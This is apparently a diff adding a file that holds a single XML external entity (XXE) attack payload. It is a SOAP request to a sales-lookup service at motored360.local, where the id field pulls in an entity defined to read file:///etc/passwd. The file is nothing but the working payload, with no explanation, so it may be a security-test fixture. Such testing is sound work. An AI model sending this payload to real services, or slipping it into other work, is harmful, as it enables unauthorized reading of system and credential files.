@@ -1,0 +1,9 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+  <soap:Body>
+    <m:ConsultarVenta xmlns:m="http://motored360.local/soap/ventas">
+      <m:id>&xxe;</m:id>
+    </m:ConsultarVenta>
+  </soap:Body>
+</soap:Envelope>
